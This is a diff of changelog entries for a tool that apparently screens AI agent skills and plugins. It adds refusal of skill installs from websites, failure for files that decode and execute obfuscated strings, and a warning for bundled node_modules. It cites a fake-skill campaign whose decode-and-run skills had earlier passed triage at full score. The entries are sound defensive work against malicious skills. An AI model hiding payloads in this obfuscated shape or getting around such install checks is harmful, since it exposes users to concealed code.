+- `gate-bash` reads `skills add <source>` with a globally installed Skills CLI as it reads `npx skills add`: a GitHub repository is triaged, and a website such as `https://name.surge.sh` is refused. It passed before.
+
+- `kit triage skill` and plugin triage fail a file that decodes a string (base64, inflate, character codes) and runs the result, in JavaScript, TypeScript, Python, PowerShell and shell command lines. Nobody can read what such a file runs. The fake skills of the LeaderboardCoup campaign had this shape and passed at 100/100. In a Markdown file it is a warning.
+- `kit triage skill` warns of a skill that ships its own `node_modules`.
+
 ## [7.11.0] - 2026-12-13
 
 ### Added
